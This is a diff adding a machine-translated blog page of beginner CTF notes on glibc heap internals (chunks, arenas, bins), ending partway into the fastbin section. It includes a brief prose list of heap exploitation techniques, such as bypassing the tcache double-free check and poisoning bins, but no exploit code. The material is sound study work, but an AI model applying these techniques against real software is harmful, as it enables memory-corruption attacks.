@@ -1,0 +1,626 @@
+<!DOCTYPE html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><title>Notes Toward a Complete Understanding of Heap for Beginner CTF Players | かえるのひみつきち</title><meta name="description" content="Notes on learning about glibc's malloc function for CTF purposes."><link rel="canonical" href="https://kashiwaba-yuki.com/ctf-learning-heap-en/"><meta name="giscus:backlink" content="https://kashiwaba-yuki.com/ctf-learning-heap-en/"><link rel="icon" type="image/png" href="/icon.png"><link rel="apple-touch-icon" href="/icon.png"><link rel="alternate" type="application/rss+xml" title="かえるのひみつきち" href="/rss.xml"><meta property="og:title" content="Notes Toward a Complete Understanding of Heap for Beginner CTF Players | かえるのひみつきち"><meta property="og:description" content="Notes on learning about glibc's malloc function for CTF purposes."><meta property="og:site_name" content="かえるのひみつきち"><meta property="og:url" content="https://kashiwaba-yuki.com/ctf-learning-heap-en/"><meta property="og:image" content="https://kashiwaba-yuki.com/media/cards/ctf-learning-heap.png"><meta property="og:type" content="article"><script>
+      try {
+        if (localStorage.getItem('theme') === 'dark') document.documentElement.dataset.theme = 'dark';
+      } catch {}
+    </script><link rel="stylesheet" href="/_astro/_..DrhQLvix.css"><link rel="stylesheet" href="/_astro/Layout.GfBs9s8v.css"></head><body><a class="skip" href="#main">Skip to content</a><header class="site-header" id="top"><div class="wrap topbar"><a href="/" class="brand" aria-label="かえるのひみつきち"><img class="site-icon" src="/icon.png" width="50" height="50" alt=""></a><nav id="navigation" aria-label="Main"><a lang="en" href="/">Home</a><a lang="en" href="/tags/">Tags</a><a lang="en" href="/archive/">Archive</a><a lang="en" href="/about/">Profile</a></nav><div class="tools"><button class="search-opener" aria-label="Search articles" aria-haspopup="dialog"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><span>Search articles</span><kbd>/</kbd></button><a class="language" href="/"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-globe" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><path d="M12 2a14.5 14.5 0 0 0 0 20 14.5 14.5 0 0 0 0-20"></path><path d="M2 12h20"></path></svg>日本語</a><button class="icon-button theme" aria-label="Dark mode"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-moon moon" aria-hidden="true"><path d="M20.985 12.486a9 9 0 1 1-9.473-9.472c.405-.022.617.46.402.803a6 6 0 0 0 8.268 8.268c.344-.215.825-.004.803.401"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-sun sun" aria-hidden="true"><circle cx="12" cy="12" r="4"></circle><path d="M12 2v2"></path><path d="M12 20v2"></path><path d="m4.93 4.93 1.41 1.41"></path><path d="m17.66 17.66 1.41 1.41"></path><path d="M2 12h2"></path><path d="M20 12h2"></path><path d="m6.34 17.66-1.41 1.41"></path><path d="m19.07 4.93-1.41 1.41"></path></svg></button><button class="icon-button nav-toggle" aria-label="Menu" aria-expanded="false" aria-controls="navigation"><svg xmlns="http://www.w3.org/2000/svg" width="23" height="23" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-menu" aria-hidden="true"><path d="M4 5h16"></path><path d="M4 12h16"></path><path d="M4 19h16"></path></svg></button></div></div></header><main id="main"><article class="reading"><a class="back" href="/tag/english/"><svg xmlns="http://www.w3.org/2000/svg" width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-left" aria-hidden="true"><path d="m12 19-7-7 7-7"></path><path d="M19 12H5"></path></svg> All articles</a><header><h1>Notes Toward a Complete Understanding of Heap for Beginner CTF Players</h1><time datetime="2022-07-06T00:00:00.000Z"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-calendar-days" aria-hidden="true"><path d="M8 2v3"></path><path d="M16 2v3"></path><rect x="3" y="3" width="18" height="18" rx="2"></rect><path d="M3 9h18"></path><path d="M8 13h.01"></path><path d="M12 13h.01"></path><path d="M16 13h.01"></path><path d="M8 17h.01"></path><path d="M12 17h.01"></path><path d="M16 17h.01"></path></svg> 2022.07.06</time><div class="chips"><a href="/tag/ctf-en/">CTF (en)</a><a href="/tag/pwn-en/">Pwn (en)</a><a href="/tag/heap-en/">Heap (en)</a><a href="/tag/english/">English</a></div></header><details class="toc" open><summary>Contents</summary><a href="#contents">Contents</a><a href="#key-points-heap-for-ctf">Key Points: Heap for CTF</a><a href="#allocating-heap-with-malloc-__libc_malloc">Allocating Heap with malloc() (__libc_malloc)</a><a href="#freeing-heap-with-free">Freeing Heap with free()</a><a href="#heap-exploitation-techniques">Heap Exploitation Techniques</a><a href="#getting-the-glibc-source-code">Getting the glibc Source Code</a><a href="#chunks">Chunks</a><a class="nested" href="#allocated-chunk">Allocated chunk</a><a class="nested" href="#free-chunk">Free chunk</a><a href="#arenas">Arenas</a><a href="#fastbin">fastbin</a><a href="#unsortedbin">unsortedbin</a><a href="#smallbin">smallbin</a><a href="#largebin">largebin</a><a href="#tcache">tcache</a><a href="#heap-exploit-practice">Heap Exploit Practice</a><a class="nested" href="#picoctf--cache-me-outside">picoCTF:  Cache Me Outside</a><a href="#summary">Summary</a><a href="#references">References</a></details><div class="prose"><blockquote>
+<p>This page has been machine-translated from the <a href="/ctf-learning-heap">original page</a>.</p>
+</blockquote>
+<p>Apparently there are many different things that can be called Heap, but for now I'll focus on learning about glibc's <code>malloc</code> function.</p>
+<!-- omit in toc -->
+<h2 id="contents">Contents</h2>
+<ul>
+<li><a href="#key-points-heap-for-ctf">Key Points: Heap for CTF</a></li>
+<li><a href="#allocating-heap-with-malloc-__libc_malloc">Allocating Heap with malloc() (__libc_malloc)</a></li>
+<li><a href="#freeing-heap-with-free">Freeing Heap with free()</a></li>
+<li><a href="#heap-exploitation-techniques">Heap Exploitation Techniques</a></li>
+<li><a href="#getting-the-glibc-source-code">Getting the glibc Source Code</a></li>
+<li><a href="#chunks">Chunks</a>
+<ul>
+<li><a href="#allocated-chunk">Allocated chunk</a></li>
+<li><a href="#free-chunk">Free chunk</a></li>
+</ul>
+</li>
+<li><a href="#arenas">Arenas</a></li>
+<li><a href="#fastbin">fastbin</a></li>
+<li><a href="#unsortedbin">unsortedbin</a></li>
+<li><a href="#smallbin">smallbin</a></li>
+<li><a href="#largebin">largebin</a></li>
+<li><a href="#tcache">tcache</a></li>
+<li><a href="#heap-exploit-practice">Heap Exploit Practice</a>
+<ul>
+<li><a href="#picoctf--cache-me-outside">picoCTF:  Cache Me Outside</a></li>
+</ul>
+</li>
+<li><a href="#summary">Summary</a></li>
+<li><a href="#references">References</a></li>
+</ul>
+<h2 id="key-points-heap-for-ctf">Key Points: Heap for CTF</h2>
+<ul>
+<li>The purpose of the heap is to persistently allocate memory regions of an appropriate size on demand</li>
+<li>The mechanism that allocates and frees heap memory is called an allocator</li>
+<li>The heap memory pool is managed by a mechanism called an arena
+<ul>
+<li>When multiple threads exist, each thread is given its own "thread arena"</li>
+</ul>
+</li>
+<li>Heap allocation is performed by increasing the program break and moving it upward</li>
+<li>The heap is managed in blocks called chunks, and on x86_64 they are aligned to 0x10-byte boundaries
+<ul>
+<li>The minimum chunk size is defined as <code>MINSIZE</code> and is 0x20 bytes</li>
+</ul>
+</li>
+<li>Freed chunks are kept as doubly linked lists
+<ul>
+<li>There is also a mechanism that manages small chunks with a singly linked list</li>
+</ul>
+</li>
+<li>Heap parameters that users can tune are managed as a single <code>malloc_par</code> per process</li>
+</ul>
+<h2 id="allocating-heap-with-malloc-__libc_malloc">Allocating Heap with malloc() (__libc_malloc)</h2>
+<blockquote>
+<p><strong>Note:</strong> The material starting on p.572 of <a href="https://amzn.to/3AEtVa7">詳解セキュリティコンテスト</a> is extremely comprehensive, so please see that for more details.</p>
+</blockquote>
+<ol>
+<li>Determine the appropriate chunk size from the requested size given to <code>__libc_malloc()</code> (requested size + 0x8 bytes, aligned to 0x10)</li>
+<li>Depending on the requested size, try to allocate a chunk in the order tcache (0x410 bytes or less) → bins</li>
+<li>Depending on where the chunk is allocated from, either <code>_int_malloc()</code> or <code>tcache_get()</code> is used</li>
+</ol>
+<p>If <code>_int_malloc()</code> is selected, processing branches according to the requested size as described in the following article.</p>
+<p>Reference: <a href="https://heap-exploitation.dhavalkapil.com/diving_into_glibc_heap/core_functions#void-_int_malloc-mstate-av-size_t-bytes">Core Functions - heap-exploitation</a></p>
+<p>For the behavior of <code>_int_malloc()</code>, refer to the UML on p.574 of <a href="https://amzn.to/3AEtVa7">詳解セキュリティコンテスト</a>.</p>
+<blockquote>
+<p><strong>Note:</strong> If you try to allocate a huge region (0x200000 bytes or more), Heap allocation is performed with <code>mmap()</code>.</p>
+</blockquote>
+<h2 id="freeing-heap-with-free">Freeing Heap with free()</h2>
+<ol>
+<li>The <code>__libc_free()</code> function is called, and it checks whether the chunk being freed was allocated with <code>mmap()</code></li>
+<li>Depending on the result, either <code>munmap_chunk()</code> or <code>_int_free()</code> is used for the free operation</li>
+<li>When <code>_int_free()</code> is used, it decides whether to link the chunk into tcache, fastbin, or somewhere else based on the size and entry count</li>
+</ol>
+<blockquote>
+<p><strong>Note:</strong> For more detailed behavior, see <a href="https://amzn.to/3AEtVa7">詳解セキュリティコンテスト</a>.</p>
+</blockquote>
+<h2 id="heap-exploitation-techniques">Heap Exploitation Techniques</h2>
+<p>Reference: <a href="https://github.com/shellphish/how2heap">how2heap: A repository for learning various heap exploitation techniques.</a></p>
+<ul>
+<li>
+<p>Leaking addresses
+To leak addresses, it seems you can use use-after-free bugs or uninitialized-memory bugs.</p>
+</li>
+<li>
+<p>Double Free
+Normally tcache detects double free through the entry's key, but by using UAF or something similar to rewrite the key, you can bypass the double-free check.</p>
+</li>
+<li>
+<p>Corrupting tcache / corrupting <code>mp_.tcache_bins</code></p>
+<p>This makes it possible to allocate memory from an arbitrary address.</p>
+</li>
+<li>
+<p>Poisoning fastbin / smallbin / largebin</p>
+</li>
+<li>
+<p>Corrupting the <code>size</code> field in a chunk header
+By enlarging the chunk size, you can make it encroach on other chunks.</p>
+</li>
+<li>
+<p>Shrinking the top size</p>
+</li>
+</ul>
+<h2 id="getting-the-glibc-source-code">Getting the glibc Source Code</h2>
+<p>For now I obtained the <code>glibc</code> source code from the following repository.</p>
+<p>It seems to be a repository mirroring the official repository.</p>
+<p>Reference: <a href="https://github.com/bminor/glibc">GitHub - bminor/glibc: Unofficial mirror of sourceware glibc repository. Updated daily.</a></p>
+<p>This time, when reading glibc, I'll basically work with <code>glibc-2.35</code>.</p>
+<h2 id="chunks">Chunks</h2>
+<p>The heap manages memory in units called chunks.</p>
+<p>On x86_64, chunks are aligned on 0x10-byte boundaries. (Twice the size of <code>size_t</code>.)</p>
+<p>Also, the minimum size of a single chunk is defined as 0x20 bytes as <code>MINSIZE</code>.</p>
+<p>This chunk header is defined by the following struct.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-comment)">/*</span>
+<span style="color:var(--astro-code-token-comment)">  This struct declaration is misleading (but accurate and necessary).</span>
+<span style="color:var(--astro-code-token-comment)">  It declares a "view" into memory allowing access to necessary</span>
+<span style="color:var(--astro-code-token-comment)">  fields at known offsets from a given base. See explanation below.</span>
+<span style="color:var(--astro-code-token-comment)">*/</span>
+
+<span style="color:var(--astro-code-token-keyword)">struct</span> malloc_chunk {
+
+  INTERNAL_SIZE_T      mchunk_prev_size;<span style="color:var(--astro-code-token-comment)">  /* Size of previous chunk (if free).  */</span>
+  INTERNAL_SIZE_T      mchunk_size;<span style="color:var(--astro-code-token-comment)">       /* Size in bytes, including overhead. */</span>
+
+  <span style="color:var(--astro-code-token-keyword)">struct</span> malloc_chunk<span style="color:var(--astro-code-token-keyword)">*</span> fd;<span style="color:var(--astro-code-token-comment)">         /* double links -- used only if free. */</span>
+  <span style="color:var(--astro-code-token-keyword)">struct</span> malloc_chunk<span style="color:var(--astro-code-token-keyword)">*</span> bk;
+
+<span style="color:var(--astro-code-token-comment)">  /* Only used for large blocks: pointer to next larger size.  */</span>
+  <span style="color:var(--astro-code-token-keyword)">struct</span> malloc_chunk<span style="color:var(--astro-code-token-keyword)">*</span> fd_nextsize;<span style="color:var(--astro-code-token-comment)"> /* double links -- used only if free. */</span>
+  <span style="color:var(--astro-code-token-keyword)">struct</span> malloc_chunk<span style="color:var(--astro-code-token-keyword)">*</span> bk_nextsize;
+};
+</code></pre>
+<p>To understand chunk structure, the diagram in the following link was very easy to follow.</p>
+<p>The low 3 bits of <code>Size of chunk</code> are assigned A/M/P in order, and they mean the following.</p>
+<ul>
+<li>A: <code>NON_MAIN＿ARENA</code>   set when the chunk is managed by another arena rather than <code>main_arena</code></li>
+<li>M: <code>IS_MMAPPED</code>   set when it is located in memory allocated by <code>mmap</code> rather than in the heap region</li>
+<li>P: <code>PREV_INUSE</code>   set when <code>prev_chunk</code> is in use</li>
+</ul>
+<p>Reference: <a href="https://heap-exploitation.dhavalkapil.com/diving_into_glibc_heap/malloc_chunk">malloc_chunk - heap-exploitation</a></p>
+<h3 id="allocated-chunk">Allocated chunk</h3>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash">    <span style="color:var(--astro-code-token-function)">chunk-</span>&gt; <span style="color:var(--astro-code-token-string)">+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+            <span style="color:var(--astro-code-token-keyword)">|</span>             <span style="color:var(--astro-code-token-function)">Size</span> <span style="color:var(--astro-code-token-string)">of</span> <span style="color:var(--astro-code-token-string)">previous</span> <span style="color:var(--astro-code-token-string)">chunk,</span> <span style="color:var(--astro-code-token-string)">if</span> <span style="color:var(--astro-code-token-string)">unallocated</span> (P <span style="color:var(--astro-code-token-string)">clear</span>)  <span style="color:var(--astro-code-token-keyword)">|</span>
+            <span style="color:var(--astro-code-token-function)">+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+            <span style="color:var(--astro-code-token-keyword)">|</span>             <span style="color:var(--astro-code-token-function)">Size</span> <span style="color:var(--astro-code-token-string)">of</span> <span style="color:var(--astro-code-token-string)">chunk,</span> <span style="color:var(--astro-code-token-string)">in</span> <span style="color:var(--astro-code-token-string)">bytes</span>                     <span style="color:var(--astro-code-token-keyword)">|</span><span style="color:var(--astro-code-token-function)">A</span><span style="color:var(--astro-code-token-keyword)">|</span><span style="color:var(--astro-code-token-function)">M</span><span style="color:var(--astro-code-token-keyword)">|</span><span style="color:var(--astro-code-token-function)">P</span><span style="color:var(--astro-code-token-keyword)">|</span>
+      <span style="color:var(--astro-code-token-function)">mem-</span>&gt; <span style="color:var(--astro-code-token-string)">+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+            <span style="color:var(--astro-code-token-keyword)">|</span>             <span style="color:var(--astro-code-token-function)">User</span> <span style="color:var(--astro-code-token-string)">data</span> <span style="color:var(--astro-code-token-string)">starts</span> <span style="color:var(--astro-code-token-string)">here...</span>                          <span style="color:var(--astro-code-token-string)">.</span>
+            <span style="color:var(--astro-code-token-function)">.</span>                                                               <span style="color:var(--astro-code-token-string)">.</span>
+            <span style="color:var(--astro-code-token-function)">.</span>             (malloc_usable_size() bytes)                      .
+            <span style="color:var(--astro-code-token-function)">.</span>                                                               <span style="color:var(--astro-code-token-keyword)">|</span>
+<span style="color:var(--astro-code-token-function)">nextchunk-</span>&gt; <span style="color:var(--astro-code-token-string)">+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+            <span style="color:var(--astro-code-token-keyword)">|</span>             (<span style="color:var(--astro-code-token-function)">size</span> <span style="color:var(--astro-code-token-string)">of</span> <span style="color:var(--astro-code-token-string)">chunk,</span> <span style="color:var(--astro-code-token-string)">but</span> <span style="color:var(--astro-code-token-string)">used</span> <span style="color:var(--astro-code-token-string)">for</span> <span style="color:var(--astro-code-token-string)">application</span> <span style="color:var(--astro-code-token-string)">data</span>)    <span style="color:var(--astro-code-token-keyword)">|</span>
+            <span style="color:var(--astro-code-token-function)">+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+            <span style="color:var(--astro-code-token-keyword)">|</span>             <span style="color:var(--astro-code-token-function)">Size</span> <span style="color:var(--astro-code-token-string)">of</span> <span style="color:var(--astro-code-token-string)">next</span> <span style="color:var(--astro-code-token-string)">chunk,</span> <span style="color:var(--astro-code-token-string)">in</span> <span style="color:var(--astro-code-token-string)">bytes</span>                <span style="color:var(--astro-code-token-keyword)">|</span><span style="color:var(--astro-code-token-function)">A</span><span style="color:var(--astro-code-token-keyword)">|</span><span style="color:var(--astro-code-token-function)">0</span><span style="color:var(--astro-code-token-keyword)">|</span><span style="color:var(--astro-code-token-function)">1</span><span style="color:var(--astro-code-token-keyword)">|</span>
+            <span style="color:var(--astro-code-token-function)">+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+</code></pre>
+<p>Looking at the structure of an allocated chunk, data is stored after the chunk size.</p>
+<p>Depending on the case, the <code>Size of previous chunk</code> area of the next chunk is also used for data.</p>
+<h3 id="free-chunk">Free chunk</h3>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash">    <span style="color:var(--astro-code-token-function)">chunk-</span>&gt; <span style="color:var(--astro-code-token-string)">+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+            <span style="color:var(--astro-code-token-keyword)">|</span>             <span style="color:var(--astro-code-token-function)">Size</span> <span style="color:var(--astro-code-token-string)">of</span> <span style="color:var(--astro-code-token-string)">previous</span> <span style="color:var(--astro-code-token-string)">chunk,</span> <span style="color:var(--astro-code-token-string)">if</span> <span style="color:var(--astro-code-token-string)">unallocated</span> (P <span style="color:var(--astro-code-token-string)">clear</span>)  <span style="color:var(--astro-code-token-keyword)">|</span>
+            <span style="color:var(--astro-code-token-function)">+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+    <span style="color:var(--astro-code-token-string-expression)">`</span><span style="color:var(--astro-code-token-function)">head:' |             Size of chunk, in bytes                     |A|0|P|</span>
+<span style="color:var(--astro-code-token-function)">      mem-&gt; +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+<span style="color:var(--astro-code-token-function)">            |             Forward pointer to next chunk in list             |</span>
+<span style="color:var(--astro-code-token-function)">            +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+<span style="color:var(--astro-code-token-function)">            |             Back pointer to previous chunk in list            |</span>
+<span style="color:var(--astro-code-token-function)">            +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+<span style="color:var(--astro-code-token-function)">            |             Unused space (may be 0 bytes long)                .</span>
+<span style="color:var(--astro-code-token-function)">            .                                                               .</span>
+<span style="color:var(--astro-code-token-function)">            .                                                               |</span>
+<span style="color:var(--astro-code-token-function)">nextchunk-&gt; +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+<span style="color:var(--astro-code-token-function)">    `foot:'</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-keyword)">|</span><span style="color:var(--astro-code-token-string-expression)">             </span><span style="color:var(--astro-code-token-function)">Size</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-string)">of</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-string)">chunk,</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-string)">in</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-string)">bytes</span><span style="color:var(--astro-code-token-string-expression)">                           </span><span style="color:var(--astro-code-token-keyword)">|</span>
+<span style="color:var(--astro-code-token-string-expression)">            </span><span style="color:var(--astro-code-token-function)">+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+<span style="color:var(--astro-code-token-string-expression)">            </span><span style="color:var(--astro-code-token-keyword)">|</span><span style="color:var(--astro-code-token-string-expression)">             </span><span style="color:var(--astro-code-token-function)">Size</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-string)">of</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-string)">next</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-string)">chunk,</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-string)">in</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-string)">bytes</span><span style="color:var(--astro-code-token-string-expression)">                </span><span style="color:var(--astro-code-token-keyword)">|</span><span style="color:var(--astro-code-token-function)">A</span><span style="color:var(--astro-code-token-keyword)">|</span><span style="color:var(--astro-code-token-function)">0</span><span style="color:var(--astro-code-token-keyword)">|</span><span style="color:var(--astro-code-token-function)">0</span><span style="color:var(--astro-code-token-keyword)">|</span>
+<span style="color:var(--astro-code-token-string-expression)">            </span><span style="color:var(--astro-code-token-function)">+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+</span>
+</code></pre>
+<p>Freed chunks additionally contain the values <code>Forward pointer to next chunk in list</code> and <code>Back pointer to previous chunk in list</code>.</p>
+<p>These correspond to the <code>fd</code> and <code>bk</code> pointers, respectively.</p>
+<h2 id="arenas">Arenas</h2>
+<p>The mechanism that manages the heap memory pool is called an arena.</p>
+<p>Arenas are defined by the following <code>malloc_state</code> struct.</p>
+<p>The main thread's arena is defined as a global variable and is not included in the heap segment.</p>
+<p>This main-thread arena exists under the name <code>main_arena</code>.</p>
+<p>Below are brief explanations of several arena-related fields.</p>
+<ul>
+<li>fastbinsY: an array of singly linked linear lists that manage fastbin chunks by size</li>
+<li>top: points to the start of the unused part of the memory pool</li>
+<li>last_remainder: keeps the one leftover chunk that was not used when an existing freed chunk was split</li>
+<li>bins: an array of doubly linked circular lists that manage unsortedbin, smallbin, and largebin</li>
+<li>binmap: a map with flags corresponding to the indices of bins that currently have chunks linked into them</li>
+<li>system_mem: the total amount of memory pool obtained from the system</li>
+</ul>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-comment)">/*</span>
+<span style="color:var(--astro-code-token-comment)">   have_fastchunks indicates that there are probably some fastbin chunks.</span>
+<span style="color:var(--astro-code-token-comment)">   It is set true on entering a chunk into any fastbin, and cleared early in</span>
+<span style="color:var(--astro-code-token-comment)">   malloc_consolidate.  The value is approximate since it may be set when there</span>
+<span style="color:var(--astro-code-token-comment)">   are no fastbin chunks, or it may be clear even if there are fastbin chunks</span>
+<span style="color:var(--astro-code-token-comment)">   available.  Given it's sole purpose is to reduce number of redundant calls to</span>
+<span style="color:var(--astro-code-token-comment)">   malloc_consolidate, it does not affect correctness.  As a result we can safely</span>
+<span style="color:var(--astro-code-token-comment)">   use relaxed atomic accesses.</span>
+<span style="color:var(--astro-code-token-comment)"> */</span>
+
+<span style="color:var(--astro-code-token-keyword)">struct</span> malloc_state
+{
+<span style="color:var(--astro-code-token-comment)">  /* Serialize access.  */</span>
+  <span style="color:var(--astro-code-token-function)">__libc_lock_define (</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> mutex)</span>;
+
+<span style="color:var(--astro-code-token-comment)">  /* Flags (formerly in max_fast).  */</span>
+  <span style="color:var(--astro-code-token-keyword)">int</span> flags;
+
+<span style="color:var(--astro-code-token-comment)">  /* Set if the fastbin chunks contain recently inserted free blocks.  */</span>
+<span style="color:var(--astro-code-token-comment)">  /* Note this is a bool but not all targets support atomics on booleans.  */</span>
+  <span style="color:var(--astro-code-token-keyword)">int</span> have_fastchunks;
+
+<span style="color:var(--astro-code-token-comment)">  /* Fastbins */</span>
+  mfastbinptr fastbinsY[NFASTBINS];
+
+<span style="color:var(--astro-code-token-comment)">  /* Base of the topmost chunk -- not otherwise kept in a bin */</span>
+  mchunkptr top;
+
+<span style="color:var(--astro-code-token-comment)">  /* The remainder from the most recent split of a small request */</span>
+  mchunkptr last_remainder;
+
+<span style="color:var(--astro-code-token-comment)">  /* Normal bins packed as described above */</span>
+  mchunkptr bins[NBINS <span style="color:var(--astro-code-token-keyword)">*</span> <span style="color:var(--astro-code-token-constant)">2</span> <span style="color:var(--astro-code-token-keyword)">-</span> <span style="color:var(--astro-code-token-constant)">2</span>];
+
+<span style="color:var(--astro-code-token-comment)">  /* Bitmap of bins */</span>
+  <span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">int</span> binmap[BINMAPSIZE];
+
+<span style="color:var(--astro-code-token-comment)">  /* Linked list */</span>
+  <span style="color:var(--astro-code-token-keyword)">struct</span> malloc_state <span style="color:var(--astro-code-token-keyword)">*</span>next;
+
+<span style="color:var(--astro-code-token-comment)">  /* Linked list for free arenas.  Access to this field is serialized</span>
+<span style="color:var(--astro-code-token-comment)">     by free_list_lock in arena.c.  */</span>
+  <span style="color:var(--astro-code-token-keyword)">struct</span> malloc_state <span style="color:var(--astro-code-token-keyword)">*</span>next_free;
+
+<span style="color:var(--astro-code-token-comment)">  /* Number of threads attached to this arena.  0 if the arena is on</span>
+<span style="color:var(--astro-code-token-comment)">     the free list.  Access to this field is serialized by</span>
+<span style="color:var(--astro-code-token-comment)">     free_list_lock in arena.c.  */</span>
+  INTERNAL_SIZE_T attached_threads;
+
+<span style="color:var(--astro-code-token-comment)">  /* Memory allocated from the system in this arena.  */</span>
+  INTERNAL_SIZE_T system_mem;
+  INTERNAL_SIZE_T max_system_mem;
+};
+</code></pre>
+<p>Regarding the <code>bins</code> inside an arena, earlier I described them as "an array of doubly linked circular lists that manage unsortedbin, smallbin, and largebin."</p>
+<p><code>bins</code> is a list of freed (non-allocated) chunks.</p>
+<p>One of the following is selected for <code>bins</code> depending on the chunk size and other factors.</p>
+<ol>
+<li>Fast bin</li>
+<li>Unsorted bin</li>
+<li>Small bin</li>
+<li>Large bin</li>
+</ol>
+<p>Here, <code>bins[2n]</code> and <code>bins[2n+1]</code> are managed as one set.</p>
+<p>These respectively play the roles of <code>fd</code> and <code>bk</code> in the list structure.</p>
+<p>To compute the address of a chunk header from a smallbin or largebin index, the following <code>bin_at</code> macro is used (<code>bin_at</code> indices start at 1).</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">typedef</span> <span style="color:var(--astro-code-token-keyword)">struct</span> malloc_chunk<span style="color:var(--astro-code-token-keyword)">*</span> mchunkptr;
+mchunkptr bins<span style="color:var(--astro-code-token-keyword)">[]</span>;<span style="color:var(--astro-code-token-comment)"> // Array of pointers to chunks</span>
+
+<span style="color:var(--astro-code-token-comment)">/* addressing -- note that bin_at(0) does not exist */</span>
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">bin_at</span>(m<span style="color:var(--astro-code-token-punctuation)">,</span> i) \
+  (mbinptr) (((<span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">*</span>) <span style="color:var(--astro-code-token-keyword)">&amp;</span>((m)<span style="color:var(--astro-code-token-punctuation)">-&gt;</span>bins[((i) <span style="color:var(--astro-code-token-keyword)">-</span> <span style="color:var(--astro-code-token-constant)">1</span>) <span style="color:var(--astro-code-token-keyword)">*</span> <span style="color:var(--astro-code-token-constant)">2</span>]))      \
+             <span style="color:var(--astro-code-token-keyword)">-</span> <span style="color:var(--astro-code-token-function)">offsetof</span> (<span style="color:var(--astro-code-token-keyword)">struct</span> malloc_chunk<span style="color:var(--astro-code-token-punctuation)">,</span> fd))
+</code></pre>
+<p><code>bins</code> manages freed (non-allocated) chunks as doubly linked circular lists using <code>fd</code> and <code>bk</code>.</p>
+<h2 id="fastbin">fastbin</h2>
+<p>Because small chunks tend to be allocated and freed frequently, a mechanism exists that manages them with a singly linked list instead of a doubly linked list, which would take more work to relink.</p>
+<p>This mechanism, introduced in glibc-2.3, is called fastbin.</p>
+<p>fastbin is managed by <code>fastbinsY</code> in the <code>malloc_state</code> mentioned above.</p>
